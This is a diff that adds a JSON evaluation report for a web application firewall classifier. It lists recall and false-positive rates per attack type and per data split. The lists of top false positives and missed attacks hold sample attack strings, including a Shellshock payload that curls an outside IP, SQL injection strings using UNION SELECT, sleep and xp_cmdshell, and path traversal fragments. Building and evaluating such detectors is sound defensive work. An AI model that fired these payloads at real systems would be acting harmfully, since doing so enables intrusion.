@@ -1,0 +1,546 @@
+{
+  "architecture": "wafi_hashed_ngram_mlp_v1",
+  "dataset_snapshot_id": "20261230_v1.2",
+  "distilled_from_teacher": true,
+  "hash_fn": "fnv1a_32",
+  "ngram_range": [
+    3,
+    5
+  ],
+  "max_bytes": 1024,
+  "num_buckets": 65536,
+  "embed_dim": 48,
+  "hidden_dim": 64,
+  "num_lang_heads": 13,
+  "weights_file": "student_model.safetensors",
+  "weights_mib": 6.01,
+  "temperature": 0.89082,
+  "thresholds": {
+    "fpr_0.1pct": 0.65772,
+    "fpr_0.5pct": 0.08092,
+    "fpr_1.0pct": 0.02959
+  },
+  "elapsed_sec": 185.65,
+  "val": {
+    "split": "val",
+    "total": 57413,
+    "attacks": 19721,
+    "benign": 37692,
+    "benign_hard": 19692,
+    "roc_auc": 0.9982,
+    "pr_auc": 0.99778,
+    "at_thresholds": {
+      "fpr_0.1pct": {
+        "threshold": 0.65772,
+        "recall_pct": 95.6,
+        "fpr_pct": 0.101,
+        "hard_benign_fpr_pct": 0.193
+      },
+      "fpr_0.5pct": {
+        "threshold": 0.08092,
+        "recall_pct": 98.25,
+        "fpr_pct": 0.501,
+        "hard_benign_fpr_pct": 0.884
+      },
+      "fpr_1.0pct": {
+        "threshold": 0.02959,
+        "recall_pct": 98.85,
+        "fpr_pct": 1.0,
+        "hard_benign_fpr_pct": 1.498
+      }
+    },
+    "per_lang_recall_at_0.5pct_fpr": {
+      "code": {
+        "total": 434,
+        "recall_pct": 82.49
+      },
+      "deser": {
+        "total": 306,
+        "recall_pct": 88.89
+      },
+      "ldap": {
+        "total": 202,
+        "recall_pct": 92.08
+      },
+      "lookup": {
+        "total": 551,
+        "recall_pct": 87.3
+      },
+      "nosql": {
+        "total": 211,
+        "recall_pct": 91.94
+      },
+      "path": {
+        "total": 3443,
+        "recall_pct": 99.04
+      },
+      "shell": {
+        "total": 1847,
+        "recall_pct": 89.39
+      },
+      "sql": {
+        "total": 9917,
+        "recall_pct": 98.93
+      },
+      "ssrf": {
+        "total": 262,
+        "recall_pct": 92.75
+      },
+      "template": {
+        "total": 413,
+        "recall_pct": 81.36
+      },
+      "xml": {
+        "total": 313,
+        "recall_pct": 94.89
+      },
+      "xpath": {
+        "total": 195,
+        "recall_pct": 92.31
+      },
+      "xss": {
+        "total": 4416,
+        "recall_pct": 99.25
+      }
+    }
+  },
+  "locked_holdout": {
+    "split": "locked_holdout",
+    "total": 106445,
+    "attacks": 40036,
+    "benign": 66409,
+    "benign_hard": 42409,
+    "roc_auc": 0.99861,
+    "pr_auc": 0.99834,
+    "at_thresholds": {
+      "fpr_0.1pct": {
+        "threshold": 0.65772,
+        "recall_pct": 95.37,
+        "fpr_pct": 0.045,
+        "hard_benign_fpr_pct": 0.066
+      },
+      "fpr_0.5pct": {
+        "threshold": 0.08092,
+        "recall_pct": 98.0,
+        "fpr_pct": 0.283,
+        "hard_benign_fpr_pct": 0.349
+      },
+      "fpr_1.0pct": {
+        "threshold": 0.02959,
+        "recall_pct": 98.79,
+        "fpr_pct": 0.894,
+        "hard_benign_fpr_pct": 0.995
+      }
+    },
+    "per_lang_recall_at_0.5pct_fpr": {
+      "code": {
+        "total": 676,
+        "recall_pct": 88.31
+      },
+      "deser": {
+        "total": 553,
+        "recall_pct": 87.88
+      },
+      "ldap": {
+        "total": 328,
+        "recall_pct": 87.8
+      },
+      "lookup": {
+        "total": 652,
+        "recall_pct": 89.11
+      },
+      "nosql": {
+        "total": 337,
+        "recall_pct": 87.83
+      },
+      "path": {
+        "total": 6734,
+        "recall_pct": 98.31
+      },
+      "shell": {
+        "total": 3521,
+        "recall_pct": 89.72
+      },
+      "sql": {
+        "total": 20292,
+        "recall_pct": 98.53
+      },
+      "ssrf": {
+        "total": 544,
+        "recall_pct": 86.21
+      },
+      "template": {
+        "total": 688,
+        "recall_pct": 88.23
+      },
+      "xml": {
+        "total": 575,
+        "recall_pct": 93.57
+      },
+      "xpath": {
+        "total": 309,
+        "recall_pct": 87.7
+      },
+      "xss": {
+        "total": 9315,
+        "recall_pct": 99.37
+      }
+    },
+    "top_false_positives": [
+      {
+        "score": 0.9873,
+        "source": "crs_regression",
+        "surface": "raw_body",
+        "value": "UNION ALL SELECT NULL,NULL,CONCAT(CONCAT('qqkjq','mxTSrPILRz'),'qvxvq')-- sqCV"
+      },
+      {
+        "score": 0.9807,
+        "source": "crs_regression",
+        "surface": "body_arg",
+        "value": "()%20{%20:;};%20/bin/bash%20-c%20\"curl%20http://135.23.158.130/.testing/shellshock.txt?vuln=22?uname=\\`top%20-a\\`\""
+      },
+      {
+        "score": 0.9728,
+        "source": "openappsec_legit",
+        "surface": "body_arg",
+        "value": "<!DOCTYPE html>"
+      },
+      {
+        "score": 0.9666,
+        "source": "openappsec_legit",
+        "surface": "cookie",
+        "value": "a%3A3%3A%7Bi%3A0%3Bi%3A2013600%3Bi%3A1%3Bi%3A2013580%3Bi%3A2%3Bi%3A2013597%3B%7D"
+      },
+      {
+        "score": 0.9656,
+        "source": "openappsec_legit",
+        "surface": "body_arg",
+        "value": "<!DOCTYPE"
+      },
+      {
+        "score": 0.9613,
+        "source": "crs_regression",
+        "surface": "body_arg",
+        "value": "select(sleep(10));"
+      },
+      {
+        "score": 0.9438,
+        "source": "openappsec_legit",
+        "surface": "body_arg",
+        "value": "wss://127.0.0.1:5903/"
+      },
+      {
+        "score": 0.9437,
+        "source": "crs_regression",
+        "surface": "body_arg",
+        "value": "xp_cmdshell+%27dir%27%3B+exec+foo"
+      },
+      {
+        "score": 0.9342,
+        "source": "openappsec_legit",
+        "surface": "cookie",
+        "value": "a%3A9%3A%7Bi%3A0%3Bi%3A1967165%3Bi%3A1%3Bi%3A1978203%3Bi%3A2%3Bi%3A1713210%3Bi%3A3%3Bi%3A1976478%3Bi%3A4%3Bi%3A1965599%3Bi%3A5%3Bi%3A1414679"
+      },
+      {
+        "score": 0.9223,
+        "source": "openappsec_legit",
+        "surface": "body_arg",
+        "value": "wss://127.0.0.1:5950/"
+      }
+    ],
+    "top_missed_attacks": [
+      {
+        "score": 0.0021,
+        "source": "modsec30d",
+        "langs": [
+          "shell"
+        ],
+        "surface": "body_arg",
+        "value": "https%3A%2F%2Fpicturesofmen.bestsexyblog.com"
+      },
+      {
+        "score": 0.0025,
+        "source": "crs_regression",
+        "langs": [
+          "shell"
+        ],
+        "surface": "body_arg",
+        "value": "time; ansible-playbook site.yml\n"
+      },
+      {
+        "score": 0.0026,
+        "source": "nuclei_vulns",
+        "langs": [
+          "sql"
+        ],
+        "surface": "uri_path",
+        "value": "/'"
+      },
+      {
+        "score": 0.0027,
+        "source": "wamm",
+        "langs": [
+          "shell"
+        ],
+        "surface": "body_arg",
+        "value": "select%20*%20from%20x%20where%20a%20%3D%20'%7B%22bp%22%3A%7B%22_pl%22%3A%221%22%2C%22A_v%22%3A%223.54.3%22%2C%22A_cn%22%3A%22ANALYTICS-VERSI"
+      },
+      {
+        "score": 0.0028,
+        "source": "modsec30d",
+        "langs": [
+          "sql"
+        ],
+        "surface": "body_arg",
+        "value": "https%3A%2F%2Fgaymenandwomenhavingsex.sexjanet.com"
+      },
+      {
+        "score": 0.0029,
+        "source": "crs_regression",
+        "langs": [
+          "sql"
+        ],
+        "surface": "body_arg",
+        "value": "id'is%20not-id--"
+      },
+      {
+        "score": 0.0029,
+        "source": "modsec30d",
+        "langs": [
+          "sql"
+        ],
+        "surface": "body_arg",
+        "value": "https%3A%2F%2Fglobey-shaving-legs.hotblognetwork.com"
+      },
+      {
+        "score": 0.0029,
+        "source": "crs_regression",
+        "langs": [
+          "shell"
+        ],
+        "surface": "body_arg",
+        "value": "time; ansible-galaxy collection install community.general\n"
+      },
+      {
+        "score": 0.003,
+        "source": "crs_regression",
+        "langs": [
+          "code",
+          "shell",
+          "lookup",
+          "template"
+        ],
+        "surface": "query",
+        "value": "I%20don%27t%20like%20gzuncompress/*comment*/()"
+      },
+      {
+        "score": 0.0032,
+        "source": "modsec30d",
+        "langs": [
+          "xss"
+        ],
+        "surface": "body_arg",
+        "value": "https%3A%2F%2Fdigicity.io%2Flight%2F+"
+      }
+    ]
+  },
+  "eval_temporal": {
+    "split": "eval_temporal",
+    "total": 815,
+    "attacks": 750,
+    "benign": 65,
+    "benign_hard": 29,
+    "roc_auc": 0.96743,
+    "pr_auc": 0.99708,
+    "at_thresholds": {
+      "fpr_0.1pct": {
+        "threshold": 0.65772,
+        "recall_pct": 69.6,
+        "fpr_pct": 0.0,
+        "hard_benign_fpr_pct": 0.0
+      },
+      "fpr_0.5pct": {
+        "threshold": 0.08092,
+        "recall_pct": 83.2,
+        "fpr_pct": 1.538,
+        "hard_benign_fpr_pct": 3.448
+      },
+      "fpr_1.0pct": {
+        "threshold": 0.02959,
+        "recall_pct": 89.33,
+        "fpr_pct": 7.692,
+        "hard_benign_fpr_pct": 17.241
+      }
+    },
+    "per_lang_recall_at_0.5pct_fpr": {
+      "code": {
+        "total": 228,
+        "recall_pct": 71.93
+      },
+      "deser": {
+        "total": 231,
+        "recall_pct": 70.56
+      },
+      "ldap": {
+        "total": 7,
+        "recall_pct": 28.57
+      },
+      "lookup": {
+        "total": 209,
+        "recall_pct": 71.77
+      },
+      "nosql": {
+        "total": 7,
+        "recall_pct": 42.86
+      },
+      "path": {
+        "total": 194,
+        "recall_pct": 87.11
+      },
+      "shell": {
+        "total": 236,
+        "recall_pct": 71.61
+      },
+      "sql": {
+        "total": 131,
+        "recall_pct": 87.79
+      },
+      "ssrf": {
+        "total": 60,
+        "recall_pct": 78.33
+      },
+      "template": {
+        "total": 224,
+        "recall_pct": 70.54
+      },
+      "xml": {
+        "total": 20,
+        "recall_pct": 75.0
+      },
+      "xpath": {
+        "total": 6,
+        "recall_pct": 33.33
+      },
+      "xss": {
+        "total": 112,
+        "recall_pct": 93.75
+      }
+    },
+    "top_false_positives": [
+      {
+        "score": 0.4371,
+        "source": "wafi_hard_benign",
+        "surface": "body_arg",
+        "value": "Run `SELECT count(*) FROM invoices GROUP BY region` before cutover."
+      }
+    ],
+    "top_missed_attacks": [
+      {
+        "score": 0.0031,
+        "source": "nuclei_cves",
+        "langs": [
+          "shell",
+          "code",
+          "lookup",
+          "template",
+          "deser"
+        ],
+        "surface": "body_arg",
+        "value": "craft\\behaviors\\FieldLayoutBehavior"
+      },
+      {
+        "score": 0.0032,
+        "source": "nuclei_cves",
+        "langs": [
+          "template"
+        ],
+        "surface": "body_arg",
+        "value": "mutation { createEmptyCart }"
+      },
+      {
+        "score": 0.0039,
+        "source": "nuclei_cves",
+        "langs": [
+          "path"
+        ],
+        "surface": "uri_path",
+        "value": "/images/gravatar../env.sha512sum"
+      },
+      {
+        "score": 0.0041,
+        "source": "nuclei_cves",
+        "langs": [
+          "sql"
+        ],
+        "surface": "raw_body",
+        "value": "------xpfyiuu8\nContent-Disposition: form-data; name=\"action\"\n\nupload_register\n------xpfyiuu8\nContent-Disposition: form-data; name=\"upload_mo"
+      },
+      {
+        "score": 0.0041,
+        "source": "nuclei_cves",
+        "langs": [
+          "shell",
+          "code",
+          "lookup",
+          "template",
+          "deser"
+        ],
+        "surface": "query",
+        "value": "extensions|general"
+      },
+      {
+        "score": 0.0042,
+        "source": "nuclei_cves",
+        "langs": [
+          "shell",
+          "code",
+          "lookup",
+          "template",
+          "deser"
+        ],
+        "surface": "body_arg",
+        "value": "%24TextField%2CdoQuickFind%2Cclear"
+      },
+      {
+        "score": 0.0043,
+        "source": "nuclei_cves",
+        "langs": [
+          "path"
+        ],
+        "surface": "query",
+        "value": "docs/../docs/images/1-001.png"
+      },
+      {
+        "score": 0.0045,
+        "source": "nuclei_cves",
+        "langs": [
+          "sql"
+        ],
+        "surface": "body_arg",
+        "value": "%7B%22bn_label_nature%22%3A%22nuclei_zqeul2xg%22%2C%22bn_template%22%3A%22%22%2C%22bn_description%22%3A%22%22%2C%22bn_condition%22%3A%22%22%"
+      },
+      {
+        "score": 0.0047,
+        "source": "nuclei_cves",
+        "langs": [
+          "shell",
+          "code",
+          "lookup",
+          "template",
+          "deser"
+        ],
+        "surface": "uri_path",
+        "value": "/iam/governance/applicationmanagement/api/v1/applications/groovyscriptstatus;.wadl"
+      },
+      {
+        "score": 0.0048,
+        "source": "nuclei_cves",
+        "langs": [
+          "xss"
+        ],
+        "surface": "uri_path",
+        "value": "{{wall}}"
+      }
+    ]
+  }
+}
